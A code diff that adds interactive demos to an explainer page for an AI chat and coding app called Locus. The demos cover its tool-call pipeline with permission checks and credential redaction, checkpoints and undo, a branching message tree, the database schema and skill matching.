+    let n = 0; if (!still) $$("#blocks button").forEach((b) => { if (!before.has(b.dataset.b)) b.animate([{ transform: "translateX(-40px)", opacity: 0 }, { transform: "none", opacity: 1 }], { duration: 320, delay: 110 * n++, easing: "ease-out", fill: "backwards" }); });
+    pick = T[i][2][0]; inside();
+  }
+  $("#turns").onclick = (e) => e.target.dataset.i && show(+e.target.dataset.i);
+  $("#blocks").onclick = (e) => { const b = e.target.closest("button"); if (b) { pick = b.dataset.b; inside(); } };
+  show(0);
+}
+
+/* ---------- tool pipeline ---------- */
+{
+  const ST = [["Parse", "JSON.parse"], ["Validate", "zod, coerce"], ["Ask", "ctx.before"], ["Run", "tool.run"], ["After", "ctx.after"], ["Shorten", "offload"], ["Clean", "vault.redact"]];
+  // Each case: a note per stage reached, then what the model reads. The last stage always runs.
+  const CASES = {
+    "Good edit": [["The arguments are valid JSON.", "They match the schema of Edit.", "decide() allows it, PreToolUse hooks agree, and the errors around the file are noted first.", "The checkpoint is written, then the file.", "The language server is asked again. Two old errors are ignored, one new error is added.", "Edit sets noOffload, so nothing is cut.", "No saved credential in the text."], "Edited src/cart.ts\n…\n\nNew errors after this edit:\nsrc/cart.ts:12 …\nFix them, unless your next edit does."],
+    "Broken JSON": [["JSON.parse fails, so the tool is never reached."], "Error: the arguments were not valid JSON (…). Call Edit again with valid arguments.", 1],
+    "Missing field": [["The arguments are valid JSON.", "zod rejects them, also after coerce() tried to turn text into the right types."], "Error: invalid arguments for Edit:\n- old_string: …\nFix them and call Edit again.", 1],
+    "Plan mode": [["The arguments are valid JSON.", "They match the schema.", "decide() says deny. The result of before() replaces the call."], "Not allowed: plan mode is on: nothing may be changed yet. Finish exploring, then call ExitPlanMode with the plan.", 1],
+    "Long result": [["The arguments are valid JSON.", "They match the schema of run_js.", "Chat tools have no before().", "The result and the console output come to 10,000 characters.", "Chat tools have no after().", "Over 6,000: the whole text goes to the blobs table. The first 3,600 and last 1,200 characters stay.", "No saved credential in the text."], "… first 3,600 characters …\n\n[… 5200 characters omitted; read_blob \"…\" has all …]\n\n… last 1,200 characters …"],
+    "Saved credential": [["The model wrote {{secret:github_token}}, never the value.", "The arguments match the schema of Bash.", "vault.uses() finds the reference, so you are asked in every mode.", "forShell() replaces it with ${LOCUS_SECRET_GITHUB_TOKEN} and passes the value as an environment variable.", "PostToolUse hooks run.", "Bash shortens its own output, with more room for failures.", "The command printed the token. redact() turns it back into its name."], "Exit code 0\nusing {{secret:github_token}}"],
+  };
+  $("#cases").innerHTML = Object.keys(CASES).map((k) => `<button class="btn small" role="radio">${k}</button>`).join("");
+  $("#pipe").innerHTML = ST.map(([a, b]) => `<div><b>${a}</b><small>${b}</small></div>`).join("") + '<div id="pod"></div>';
+  const cells = $$("#pipe > div:not(#pod)"), pod = $("#pod"); let job = 0;
+  async function go(k) {
+    const mine = ++job, [notes, text, bad] = CASES[k], log = $("#plog"); log.innerHTML = "";
+    $$("#cases button").forEach((b) => b.setAttribute("aria-checked", b.textContent === k)); cells.forEach((c) => (c.className = "")); pod.style.background = "#fff";
+    const to = (i) => { pod.style.left = `calc(${i} * 100% / 7)`; cells[i].className = "on"; };
+    for (let i = 0; i < notes.length; i++) {
+      to(i); log.insertAdjacentHTML("beforeend", `<p><b>${ST[i][0]}:</b> ${esc(notes[i])}</p>`);
+      await pause(620); if (mine !== job) return;
+    }
+    if (bad) { pod.style.background = C.you; await pause(350); if (mine !== job) return; to(6); await pause(500); if (mine !== job) return; } else pod.style.background = C.kept;
+    log.insertAdjacentHTML("beforeend", `<p style="margin-top:8px"><b>The model reads:</b></p><pre class="${bad ? "bad" : ""}">${esc(text)}</pre>`);
+  }
+  $("#cases").onclick = (e) => e.target.matches("button") && go(e.target.textContent);
+  go("Good edit");
+}
+{
+  const PAR = { Read: 1, Grep: 1, Glob: 1, web_fetch: 1, Edit: 0, Bash: 0 }, LEN = { Read: .7, Grep: 1.1, Glob: .8, web_fetch: 2.2, Edit: 1, Bash: 2 };
+  let calls = ["Read", "Grep", "web_fetch", "Edit", "Read", "Bash"], t = 0; const cv = $("#gantt"), [g, size] = fit(cv);
+  $("#gadd").innerHTML = Object.keys(PAR).map((k) => `<button class="btn small" data-c="${k}"><code>${k}</code></button>`).join("") + '<button class="btn small" data-c="">Clear</button>';
+  /** The grouping loop of executeTools(). */
+  function plan() {
+    const bars = []; let at = 0;
+    for (let i = 0; i < calls.length; ) {
+      let j = i; while (j < calls.length && PAR[calls[j]]) j++;
+      if (j === i) j++;
+      for (let n = i; n < j; n++) bars.push({ n, name: calls[n], a: at, b: at + LEN[calls[n]] });
+      at = Math.max(...bars.slice(i).map((b) => b.b)); i = j;
+    }
+    return [bars, at];
+  }
+  const draw = (dt) => {
+    const [bars, end] = plan(), { w, h } = size, x0 = 100, k = (w - x0 - 20) / Math.max(end, 5), row = Math.min(34, (h - 34) / Math.max(1, calls.length)); t = still ? end : Math.min(end + 1.5, t + dt);
+    g.clearRect(0, 0, w, h); g.font = `600 16px ${DISPLAY}`; g.textBaseline = "middle";
+    for (const b of bars) {
+      const y = 10 + b.n * row; g.fillStyle = C.pale; g.fillText(b.name, 0, y + row / 2 - 2);
+      g.fillStyle = C["petrol-2"]; g.fillRect(x0, y, w - x0, row - 5);
+      const e = Math.min(b.b, t); if (e > b.a) { g.fillStyle = PAR[b.name] ? C.kept : C.now; g.fillRect(x0 + b.a * k, y, (e - b.a) * k, row - 5); }
+    }
+    if (calls.length) { g.fillStyle = "#fff"; g.fillRect(x0 + Math.min(t, end) * k, 4, 3, calls.length * row + 4); g.fillText(t >= end ? "All results go back, in call order" : "Running", x0, 24 + calls.length * row); }
+    else { g.fillStyle = C.pale; g.fillText("Add a call", 0, 24); }
+  };
+  $("#gadd").onclick = (e) => { const b = e.target.closest("button"); if (!b) return; calls = b.dataset.c ? [...calls, b.dataset.c].slice(-8) : []; t = 0; draw(0); };
+  size.changed = () => draw(0); draw(0); if (!still) animate(cv, draw);
+}
+
+/* ---------- checkpoints ---------- */
+{
+  const F = ["a.ts", "b.ts", "c.ts"]; let before, after, now, undone;
+  const same = (x, y) => F.filter((f) => x[f] !== y[f]);
+  function paint(text, pop = []) {
+    const cell = (tree, f, name) => !tree ? '<div class="f none">not recorded</div>' : `<div class="f ${tree[f] === "yours" ? "usr" : tree[f] === "new" ? "ch" : ""} ${name === "now" && pop.includes(f) ? "pop" : ""}">${{ old: "as before", new: "changed by the turn", yours: "changed by you" }[tree[f]]}</div>`;
+    $("#trees").innerHTML = `<span></span><code>before_tree</code><code>after_tree</code><code>project now</code>` + F.map((f) => `<code>${f}</code>${cell(before, f)}${cell(after, f)}${cell(now, f, "now")}`).join("");
+    $("#utext").textContent = text; if (pop.length) setTimeout(() => $$("#trees .pop").forEach((x) => x.classList.remove("pop")), 450);
+    $("#uTurn").disabled = !!before; $("#uYou").disabled = !after || undone || now["b.ts"] === "yours"; $("#uUndo").disabled = !after || undone;
+  }
+  const reset = () => { before = after = null; undone = false; now = { "a.ts": "old", "b.ts": "old", "c.ts": "old" }; paint("The turn will change a.ts and b.ts."); };
+  $("#uTurn").onclick = async () => { before = { ...now }; paint("begin(): git add -A and write-tree, before the first Edit, Write or Bash."); await pause(1100); if (!before) return; now = { ...now, "a.ts": "new", "b.ts": "new" }; after = { ...now }; paint("mark(): a second tree. The diff of the two is the turn's change list, whatever made the changes.", ["a.ts", "b.ts"]); };
+  $("#uYou").onclick = () => { now["b.ts"] = "yours"; paint("b.ts now differs from after_tree. Undo will notice.", ["b.ts"]); };
+  $("#uUndo").onclick = () => {
+    const changed = same(before, after), since = same(after, now), restored = changed.filter((f) => !since.includes(f)), skipped = changed.filter((f) => since.includes(f));
+    restored.forEach((f) => (now[f] = before[f])); undone = true;
+    paint(`undo() returns { restored: [${restored.join(", ")}], skipped: [${skipped.join(", ")}] }. ${skipped.length ? "Your later edit is left alone and reported." : "Nothing was changed since, so every file goes back."}`, restored);
+  };
+  $("#uReset").onclick = reset; reset();
+}
+
+/* ---------- message tree ---------- */
+{
+  let rows, leaf, n; const svg = $("#mtree");
+  const kids = (id) => rows.filter((r) => r.parent === id), get = (id) => rows.find((r) => r.id === id);
+  const path = (id = leaf) => { const out = []; for (let c = get(id); c; c = get(c.parent)) out.unshift(c); return out; };
+  const add = (role, parent) => { const r = { id: "m_" + ++n, role, parent }; rows.push(r); leaf = r.id; return r; };
+  const place = () => { let lane = 0; const walk = (r, d) => { r.d = d; const k = kids(r.id); if (!k.length) r.y = lane++; else { k.forEach((c) => walk(c, d + 1)); r.y = k[0].y; } }; kids(null).forEach((r) => walk(r, 0)); return lane; };
+  function paint(fresh = []) {
+    const lanes = place(), on = new Set(path().map((r) => r.id)), H = Math.max(200, lanes * 62 + 20), X = (r) => 10 + r.d * 136, Y = (r) => 20 + r.y * 62;
+    svg.setAttribute("viewBox", `0 0 1100 ${H}`);
+    svg.innerHTML = rows.filter((r) => r.parent).map((r) => { const p = get(r.parent), a = X(p) + 104, y = Y(p) + 20, b = X(r), z = Y(r) + 20; return `<path class="${on.has(r.id) ? "on" : ""}" data-f="${fresh.includes(r.id) ? 1 : ""}" pathLength="1" d="M${a} ${y}C${a + 18} ${y} ${b - 18} ${z} ${b} ${z}"/>`; }).join("") +
+      rows.map((r) => `<g class="n ${on.has(r.id) ? "on" : ""} ${r.id === leaf ? "leaf" : ""}" data-id="${r.id}" tabindex="0" role="button" aria-label="${r.id}, ${r.role}"><rect x="${X(r)}" y="${Y(r)}" width="104" height="40" rx="${r.role === "user" ? 20 : 3}"/><text x="${X(r) + 14}" y="${Y(r) + 26}">${r.role === "user" ? "You" : "Locus"} ${r.id.slice(2)}</text></g>`).join("");
+    if (!still) { $$('path[data-f="1"]', svg).forEach((p) => p.animate([{ strokeDasharray: 1, strokeDashoffset: 1 }, { strokeDasharray: 1, strokeDashoffset: 0 }], { duration: 450 })); fresh.forEach((id) => $(`[data-id="${id}"]`, svg)?.animate([{ opacity: 0 }, { opacity: 1 }], { duration: 500 })); }
+    $("#mpath").textContent = `leaf_id = ${leaf}\npath()  = ${path().map((r) => r.id).join(" > ")}\nrows    = ${rows.length}, nothing deleted`;
+    $("#tSend").disabled = path().length >= 8; $("#tRegen").disabled = $("#tEdit").disabled = rows.length > 15;
+  }
+  const turn = (parent) => { const u = add("user", parent), a = add("assistant", u.id); return [u.id, a.id]; };
+  const reset = () => { rows = []; n = 0; leaf = null; turn(null); turn(leaf); paint(); };
+  $("#tSend").onclick = () => paint(turn(leaf));
+  $("#tRegen").onclick = () => paint([add("assistant", get(leaf).parent).id]);
+  $("#tEdit").onclick = () => paint(turn(get(get(leaf).parent).parent));
+  $("#tReset").onclick = reset;
+  // selectBranch(): to the chosen message, then down its newest descendants.
+  const select = (e) => { const g = e.target.closest?.(".n"); if (!g) return; leaf = g.dataset.id; for (let k = kids(leaf); k.length; k = kids(leaf)) leaf = k[k.length - 1].id; const id = g.dataset.id; paint(); $(`[data-id="${id}"]`, svg).focus({ preventScroll: true }); };
+  svg.onclick = select; svg.onkeydown = (e) => { if (e.key === "Enter" || e.key === " ") { e.preventDefault(); select(e); } };
+  reset(); turn("m_2"); paint();
+}
+
+/* ---------- schema, generated from server/db.ts ---------- */
+const DB = [{"name":"conversations","cols":[["id","TEXT primary key",""],["title","TEXT",""],["title_source","TEXT",""],["created_at","INTEGER",""],["updated_at","INTEGER",""],["effort","TEXT",""],["effort_mode","TEXT",""],["incognito","INTEGER",""],["pinned","INTEGER",""],["system_snapshot","TEXT",""],["leaf_id","TEXT",""],["last_prompt_tokens","INTEGER",""],["mode","TEXT",""],["workspace_id","TEXT",""],["permission","TEXT",""]]},{"name":"messages","cols":[["id","TEXT primary key",""],["conversation_id","TEXT","conversations"],["parent_id","TEXT",""],["role","TEXT",""],["parts","TEXT",""],["llm","TEXT",""],["meta","TEXT",""],["summary","TEXT",""],["created_at","INTEGER",""]]},{"name":"messages_fts","cols":[["text","indexed text",""],["conversation_id","stored only",""],["message_id","stored only",""]]},{"name":"artifacts","cols":[["id","TEXT primary key",""],["conversation_id","TEXT","conversations"],["title","TEXT",""],["kind","TEXT",""],["language","TEXT",""],["version","INTEGER",""],["created_at","INTEGER",""],["updated_at","INTEGER",""]]},{"name":"artifact_versions","cols":[["artifact_id","TEXT","artifacts"],["version","INTEGER",""],["content","TEXT",""],["note","TEXT",""],["message_id","TEXT",""],["created_at","INTEGER",""]]},{"name":"memories","cols":[["id","TEXT primary key",""],["content","TEXT",""],["kind","TEXT",""],["entities","TEXT",""],["importance","INTEGER",""],["created_at","INTEGER",""],["valid_from","INTEGER",""],["invalid_at","INTEGER",""],["superseded_by","TEXT",""],["source_conversation","TEXT",""],["source_message","TEXT",""],["access_count","INTEGER",""],["last_accessed","INTEGER",""],["pinned","INTEGER",""]]},{"name":"memories_fts","cols":[["content","indexed text",""],["entities","indexed text",""],["memory_id","stored only",""]]},{"name":"blobs","cols":[["id","TEXT primary key",""],["conversation_id","TEXT",""],["label","TEXT",""],["content","TEXT",""],["created_at","INTEGER",""]]},{"name":"images","cols":[["id","TEXT primary key",""],["conversation_id","TEXT","conversations"],["name","TEXT",""],["mime","TEXT",""],["data","BLOB",""],["created_at","INTEGER",""]]},{"name":"files","cols":[["id","TEXT primary key",""],["conversation_id","TEXT","conversations"],["name","TEXT",""],["origin","TEXT",""],["data","BLOB",""],["created_at","INTEGER",""]]},{"name":"exchanges","cols":[["id","TEXT primary key",""],["conversation_id","TEXT","conversations"],["workspace_id","TEXT",""],["asked","TEXT",""],["answered","TEXT",""],["created_at","INTEGER",""]]},{"name":"exchange_chunks","cols":[["id","INTEGER primary key",""],["exchange_id","TEXT","exchanges"],["text","TEXT",""],["embedder","TEXT",""],["vector","BLOB",""]]},{"name":"exchange_fts","cols":[["rowid","INTEGER",""],["text","indexed text",""]]},{"name":"ui_state","cols":[["surface_id","TEXT primary key",""],["state","TEXT",""],["updated_at","INTEGER",""]]},{"name":"workspaces","cols":[["id","TEXT primary key",""],["path","TEXT",""],["name","TEXT",""],["check_command","TEXT",""],["check_enabled","INTEGER",""],["allow","TEXT",""],["trusted_hash","TEXT",""],["created_at","INTEGER",""],["last_used_at","INTEGER",""]]},{"name":"checkpoints","cols":[["message_id","TEXT primary key",""],["conversation_id","TEXT","conversations"],["workspace_id","TEXT",""],["before_tree","TEXT",""],["after_tree","TEXT",""],["undone_at","INTEGER",""],["created_at","INTEGER",""]]},{"name":"connectors","cols":[["id","TEXT primary key",""],["slug","TEXT",""],["name","TEXT",""],["catalog_id","TEXT",""],["kind","TEXT",""],["url","TEXT",""],["command","TEXT",""],["args","TEXT",""],["auth","TEXT",""],["enabled","INTEGER",""],["tools","TEXT",""],["policies","TEXT",""],["error","TEXT",""],["created_at","INTEGER",""]]},{"name":"secrets","cols":[["id","TEXT primary key",""],["value","TEXT",""]]},{"name":"settings","cols":[["key","TEXT primary key",""],["value","TEXT",""]]}];
+{
+  const WHAT = {
+    conversations: "One row per chat, in either mode. system_snapshot is the frozen front of its prompt.", messages: "The message tree. parts is what you see, llm is what the model reads.", messages_fts: "Search over visible text, for the sidebar.",
+    workspaces: "Project folders opened in code mode, with your “always allow” rules.", checkpoints: "Git tree ids around each turn that changed files.", artifacts: "Documents in the side panel.", artifact_versions: "Every version, so an edit can be traced.",
+    memories: "Facts. A replaced fact gets invalid_at and superseded_by.", memories_fts: "Search over facts and their names.", exchanges: "Each question with its answer, word for word.", exchange_chunks: "Windows of about 1,000 characters, with a vector if meaning search is on.", exchange_fts: "Search over those windows. A trigger removes deleted ones.",
+    blobs: "Whole tool results that were too long for the prompt.", images: "Pictures. Messages hold only their ids.", files: "Attachments and files that Python made.", ui_state: "What you entered in generated apps and interfaces.", connectors: "MCP servers, their last tool list and your choice per tool.", secrets: "Encrypted tokens and saved credentials.", settings: "Key and value.",
+  };
+  const SOFT = [["conversations", "leaf_id", "messages"], ["conversations", "workspace_id", "workspaces"], ["messages", "parent_id", "messages"], ["checkpoints", "message_id", "messages"], ["checkpoints", "workspace_id", "workspaces"], ["artifact_versions", "message_id", "messages"], ["memories", "source_conversation", "conversations"], ["memories", "source_message", "messages"], ["exchanges", "workspace_id", "workspaces"], ["blobs", "conversation_id", "conversations"], ["messages_fts", "message_id", "messages"], ["messages_fts", "conversation_id", "conversations"], ["memories_fts", "memory_id", "memories"], ["exchange_fts", "rowid", "exchange_chunks"]];
+  const links = [...DB.flatMap((t) => t.cols.filter((c) => c[2]).map((c) => [t.name, c[0], c[2], 1])), ...SOFT];
+  const box = $("#tables"), order = ["messages_fts", "messages", "checkpoints", "artifact_versions", "conversations", "workspaces", "artifacts", "exchanges", "blobs", "exchange_fts", "exchange_chunks", "files", "memories_fts", "memories", "images", "connectors", "secrets", "settings", "ui_state"];
+  box.innerHTML = "<svg></svg>" + order.map((n) => `<button data-t="${n}">${n}</button>`).join("");
+  let cur = "messages";
+  function show(name, move = true) {
+    cur = name; const t = DB.find((x) => x.name === name), mine = links.filter((l) => l[0] === name || l[2] === name), svg = $("svg", box);
+    $$("button", box).forEach((b) => { b.setAttribute("aria-pressed", b.dataset.t === name); b.classList.toggle("rel", mine.some((l) => l[0] === b.dataset.t || l[2] === b.dataset.t)); });
+    const o = box.getBoundingClientRect(), mid = (n) => { const r = $(`[data-t="${n}"]`, box).getBoundingClientRect(); return { x: r.left - o.left + r.width / 2, y: r.top - o.top + r.height / 2, w: r.width / 2, h: r.height / 2 }; };
+    // From edge to edge, so lines stay out of the labels.
+    const edge = (a, b) => { const dx = b.x - a.x, dy = b.y - a.y, s = Math.min(dx ? a.w / Math.abs(dx) : 9, dy ? a.h / Math.abs(dy) : 9); return `${a.x + dx * s} ${a.y + dy * s}`; };
+    svg.innerHTML = mine.filter((l) => l[0] !== l[2]).map((l) => { const a = mid(l[0]), b = mid(l[2]); return `<path class="${l[3] ? "" : "soft"}" d="M${edge(a, b)}L${edge(b, a)}"/>`; }).join("");
+    if (!still && move) $$("path", svg).forEach((p) => p.animate([{ opacity: 0, strokeWidth: 12 }, { opacity: 1, strokeWidth: 3 }], { duration: 420, easing: "ease-out" }));
+    $("#tname").textContent = name; $("#twhat").textContent = WHAT[name];
+    $("#cols").innerHTML = t.cols.map(([c, ty]) => { const l = links.find((x) => x[0] === name && x[1] === c); return `<tr><td>${c}</td><td>${ty}${l ? `, to ${l[2]}` : ""}</td></tr>`; }).join("");
+  }
+  box.onclick = (e) => e.target.dataset.t && show(e.target.dataset.t);
+  new ResizeObserver(() => show(cur, false)).observe(box); show(cur);
+}
+
+/* ---------- skills: skills/index.json and src/server/skills/rank.ts, bundled unchanged ---------- */
+"use strict";var LocusRank=(()=>{var c=Object.defineProperty;var d=Object.getOwnPropertyDescriptor;var p=Object.getOwnPropertyNames;var f=Object.prototype.hasOwnProperty;var y=(t,e)=>{for(var a in e)c(t,a,{get:e[a],enumerable:!0})},b=(t,e,a,h)=>{if(e&&typeof e=="object"||typeof e=="function")for(let o of p(e))!f.call(t,o)&&o!==a&&c(t,o,{get:()=>e[o],enumerable:!(h=d(e,o))||h.enumerable});return t};var T=t=>b(c({},"__esModule",{value:!0}),t);var x={};y(x,{rankText:()=>k,words:()=>l});var S=new Set("a an and are as at be but by can could do does for from get give had has have help how i if in into is it its just let like make me my need new not now of on one or our please should so some that the their them then there these they this to up us use used using want was we what when where which who why will with would you your also about any all more".split(" ")),l=t=>(t.toLowerCase().replace(/([a-z])([A-Z])/g,"$1 $2").match(/[\p{L}\p{N}]{2,}/gu)??[]).filter(e=>!S.has(e)),$=(t,e)=>t===e||t.length>3&&e.length>3&&(t.startsWith(e)||e.startsWith(t));function k(t,e,a){let h=[...new Set(l(e.replace(/([a-z])([A-Z])/g,"$1 $2")))].slice(0,24);if(!h.length)return[];let o=t.map(n=>{let s=a(n);return{item:n,name:new Set(l(s.name.replace(/([a-z])([A-Z])/g,"$1 $2"))),body:new Set(l(s.body))}}),g=(n,s)=>n.has(s)||[...n].some(r=>$(r,s)),i=h.map(n=>o.map(s=>g(s.name,n)?3:g(s.body,n)?1:0)),m=i.map(n=>Math.log(1+o.length/(1+n.filter(Boolean).length)));return o.map(({item:n},s)=>({item:n,score:i.reduce((r,u,w)=>r+u[s]*m[w],0),hits:i.filter(r=>r[s]).length,nameHits:i.filter(r=>r[s]===3).length})).filter(n=>n.score>0).sort((n,s)=>s.score-n.score)}return T(x);})();
+const SKILLS = [{"name":"using-chat-well","description":"How to handle a larger request in chat: research, a decision, a plan, a long explanation, or work that takes several steps and ends in something the user keeps.","what":"Research, planning and decisions","match":"\\b(?:research|investigate|deep dive|pros and cons|should i|help me (?:decide|choose|plan|understand|learn)|make a plan|plan (?:a|an|my|the|our)|step by step|compare .{3,60} (?:and|or|vs))\\b","code":false,"by":"By Locus","files":0,"chars":1947},{"name":"office-documents","description":"Write Word documents, PowerPoint slides, Excel sheets and PDFs in chat: reports, letters, memos, proposals, résumés, minutes, decks, budgets, trackers.","what":"Documents, slides and sheets, made in chat","match":"\\b(?:word (?:doc|file|document)|docx?|pptx?|powerpoint|slides?|slide ?deck|pitch deck|presentation|excel|xlsx?|spreadsheet|budget sheet|cover letter|r[eé]sum[eé]|curriculum vitae|memo|meeting minutes|minutes of|proposal|invoice|business letter|formal letter|report)\\b","code":false,"by":"By Locus","files":0,"chars":2463},{"name":"web-pages-and-svg","description":"Make a web page, landing page, HTML prototype, dashboard mock-up, poster, icon, logo or SVG illustration as an artifact that works on its own.","what":"Small pages, icons and pictures","match":"\\b(?:web ?page|web ?site|landing page|html|svg|icons?|logo|poster|mock-?up|prototype|portfolio (?:site|page)|illustration)\\b","code":false,"by":"By Locus","files":0,"chars":2165},{"name":"frontend-design","description":"Guidance for distinctive, intentional visual design when building new UI or reshaping an existing one. Helps with aesthetic direction, typography, and making choices that don't read as templated defaults.","what":"Interfaces that do not look generic","match":"\\b(?:landing page|web ?site|home ?page|front-?end|ui design|redesign|portfolio (?:site|page))\\b","code":false,"by":"From anthropics/skills","files":1,"chars":9074},{"name":"algorithmic-art","description":"Creating algorithmic art using p5.js with seeded randomness and interactive parameter exploration. Use this when users request creating art using code, generative art, algorithmic art, flow fields, or particle systems. Create original algorithmic art rather than copying existing artists' work to avoid copyright violations.","what":"Generative art with p5.js","match":"\\b(?:generative art|algorithmic art|flow field|creative coding|p5\\.?js)\\b","code":false,"by":"From anthropics/skills","files":3,"chars":19327},{"name":"internal-comms","description":"A set of resources to help me write all kinds of internal communications, using the formats that my company likes to use. Claude should use this skill whenever asked to write some sort of internal communications (status reports, leadership updates, 3P updates, company newsletters, FAQs, incident reports, project updates, etc.).","what":"Status reports and newsletters","match":"\\b(?:status (?:report|update)|newsletter|company update|incident report|3p update)\\b","code":false,"by":"From anthropics/skills","files":5,"chars":1098},{"name":"humanizer","description":"Rewrite AI-sounding text so it reads like the writer without changing what it says. Use when editing or reviewing prose for AI tells: not-X-but-Y contrasts, one-line closers, staged openers, forced triads, dashes everywhere, inflated claims, sales language, stock AI words, bold labels, or filler.","what":"Removes the sound of AI writing","match":"\\b(?:humani[sz]e|sounds? (?:like )?(?:an? )?(?:ai|robot)|less (?:ai|robotic)|more (?:human|natural))\\b","code":false,"by":"From blader/humanizer","files":1,"chars":21301},{"name":"docx","description":"Use this skill whenever the user wants to create, read, edit, or manipulate Word documents (.docx files) or Word templates (.dotx files). Triggers include: any mention of 'Word doc', 'word document', '.docx', '.dotx', or requests to produce professional documents with formatting like tables of contents, headings, page numbers, or letterheads. Also use when extracting or reorganizing content from .docx or .dotx files, inserting or replacing images in documents, performing find-and-replace in Word files, working with tracked changes or comments, or converting content into a polished Word document. If the user asks for a 'report', 'memo', 'letter', 'template', or similar deliverable as a Word or .docx file, use this skill. Do NOT use for PDFs, spreadsheets, Google Docs, or general coding tasks unrelated to document generation.","what":"Word files","match":"\\b(?:docx|word (?:doc|file|document))\\b","code":true,"by":"From anthropics/skills","files":60,"chars":6532},{"name":"xlsx","description":"Use this skill any time a spreadsheet file is the primary input or output. This means any task where the user wants to: open, read, edit, or fix an existing .xlsx, .xlsm, .xltx, .csv, or .tsv file (e.g., adding columns, computing formulas, formatting, charting, cleaning messy data); create a new spreadsheet from scratch or from other data sources; or convert between tabular file formats. Trigger especially when the user references a spreadsheet file by name or path — even casually (like \\\"the xlsx in my downloads\\\") — and wants something done to it or produced from it. Also trigger for cleaning or restructuring messy tabular data files (malformed rows, misplaced headers, junk data) into proper spreadsheets. The deliverable must be a spreadsheet file. Do NOT trigger when the primary deliverable is a Word document, HTML report, standalone Python script, database pipeline, or Google Sheets API integration, even if tabular data is involved.","what":"Excel files","match":"\\b(?:xlsx|excel|spreadsheet)\\b","code":true,"by":"From anthropics/skills","files":52,"chars":8692},{"name":"pptx","description":"Use this skill any time a .pptx or .potx file is involved in any way — as input, output, or both. This includes: creating slide decks, pitch decks, or presentations; reading, parsing, or extracting text from any .pptx or .potx file (even if the extracted content will be used elsewhere, like in an email or summary); editing, modifying, or updating existing presentations; combining or splitting slide files; working with templates (.potx), layouts, speaker notes, or comments. Trigger whenever the user mentions \\\"deck,\\\" \\\"slides,\\\" \\\"presentation,\\\" or references a .pptx or .potx filename, regardless of what they plan to do with the content afterward. If a .pptx or .potx file needs to be opened, created, or touched, use this skill.","what":"PowerPoint files","match":"\\b(?:pptx|powerpoint|slide ?deck)\\b","code":true,"by":"From anthropics/skills","files":57,"chars":27357},{"name":"pdf","description":"Use this skill whenever the user wants to do anything with PDF files. This includes reading or extracting text/tables from PDFs, combining or merging multiple PDFs into one, splitting PDFs apart, rotating pages, adding watermarks, creating new PDFs, filling PDF forms, encrypting/decrypting PDFs, extracting images, and OCR on scanned PDFs to make them searchable. If the user mentions a .pdf file or asks to produce one, use this skill.","what":"Read, fill, merge and make PDFs","match":"\\bpdfs?\\b","code":true,"by":"From anthropics/skills","files":11,"chars":7511},{"name":"frontend-slides","description":"Create stunning, animation-rich HTML presentations from scratch or by converting PowerPoint files. Use when the user wants to build a presentation, convert a PPT/PPTX to web, or create slides for a talk/pitch. Helps non-designers discover their aesthetic through visual exploration rather than abstract choices.","what":"Slide decks as web pages","match":"\\b(?:html (?:slides|deck|presentation)|web (?:slides|deck|presentation))\\b","code":true,"by":"From zarazhangrui/frontend-slides","files":79,"chars":27700}];
+/** The bundled part of Skills.suggest(). */
+const suggestSkills = (text, code) => SKILLS.filter((s) => (code || !s.code) && new RegExp(s.match, "i").test(text) && !(code && s.name === "office-documents")).slice(0, 3);
+/** The skill part of ToolSearch. */
+function searchSkills(query, code) {
+  const found = LocusRank.rankText(SKILLS.filter((s) => code || !s.code), query.replace(/\bskills?\b/gi, ""), (s) => ({ name: s.name, body: s.description })).filter((r) => r.nameHits || r.hits > 1);
+  return found.filter((r) => r.score >= found[0].score * 0.4).slice(0, 6).map((r) => r.item);
+}
+{
+  const TRY = ["Make a pitch deck for my startup", "Turn this PDF into a spreadsheet", "Make this email sound less robotic", "Design a landing page", "Write an update for our leadership team", "Why is the sky blue?"];
+  let code = false, job = 0, timer = 0; const input = $("#kMsg"), flow = $("#kFlow");
+  $("#kTry").innerHTML = TRY.map((t) => `<button class="btn small">${t}</button>`).join("");
+  $("#kGrid").innerHTML = SKILLS.map((s) => `<div data-k="${s.name}"><b>${s.name}</b><small>${s.what}</small><small>${s.by}${s.code ? ", code mode only" : ""}</small></div>`).join("");
+  const mark = (list, cls) => list.forEach((s) => ($(`#kGrid [data-k="${s.name}"]`).className = cls));
+  async function go() {
+    const mine = ++job, text = input.value.trim(); flow.innerHTML = "";
+    $$("#kMode button").forEach((b) => b.setAttribute("aria-checked", (b.dataset.m === "code") === code));
+    $$("#kGrid > div").forEach((d, i) => (d.className = SKILLS[i].code && !code ? "off" : ""));
+    if (!text) return;
+    const step = async (who, body, cls) => { if (mine !== job) return false; flow.insertAdjacentHTML("beforeend", `<li><b>${who}</b><pre${cls ? ` style="border-left:6px solid ${cls}"` : ""}>${esc(body)}</pre></li>`); if (!still) flow.lastChild.animate([{ opacity: 0, transform: "translateX(-24px)" }, { opacity: 1, transform: "none" }], { duration: 300, easing: "ease-out" }); await pause(1100); return mine === job; };
+    const hint = suggestSkills(text, code);
+    let pick = hint[0];
+    mark(hint, "hint");
+    const note = hint.length ? `skills that may fit, load one with Skill before you start: ${hint.map((s) => `${s.name} (${s.description.slice(0, 90)})`).join("; ")}` : "";
+    if (!(await step("Locus sends", `<context>\ntime: …${note ? "\n" + note : ""}\n</context>\n\n${text}`, C.now))) return;
+    if (!pick) {
+      const found = searchSkills(text, code);
+      if (!found.length) return void step("The model", "No skill fits, so nothing is loaded and nothing is spent. It simply answers.", C.kept);
+      if (!(await step("If it looks", `No hint this time. The model can search by itself:\nToolSearch({ "query": ${JSON.stringify(text)} })`, C.back))) return;
+      mark(found, "found"); pick = found[0];
+      if (!(await step("Locus returns", `Skills, to load with Skill:\n${found.map((s) => `- ${s.name}: ${s.description.slice(0, 160)}`).join("\n")}`, C.back))) return;
+    }
+    if (!(await step("The model calls", `Skill({ "skill": "${pick.name}" })`, "#fff"))) return;
+    mark([pick], "used");
+    if (!(await step("Locus returns", `Skill ${pick.name}. Folder: …/skills/${pick.name}\n${pick.files ? `Other files (file: "name" reads one): ${pick.files} of them\n` : ""}\n… the text of SKILL.md, ${pick.chars.toLocaleString("en")} characters …`, C.kept))) return;
+    step("Then", `The model follows the instructions with its normal tools.${pick.files ? " It opens the other files only if it needs them." : ""}\nThe loaded text stays when old tool results are cleared.`);
+  }
+  $("#kTry").onclick = (e) => { if (e.target.matches("button")) { input.value = e.target.textContent; go(); } };
+  $("#kMode").onclick = (e) => { if (e.target.dataset.m) { code = e.target.dataset.m === "code"; go(); } };
+  input.oninput = () => { clearTimeout(timer); job++; timer = setTimeout(go, 450); };
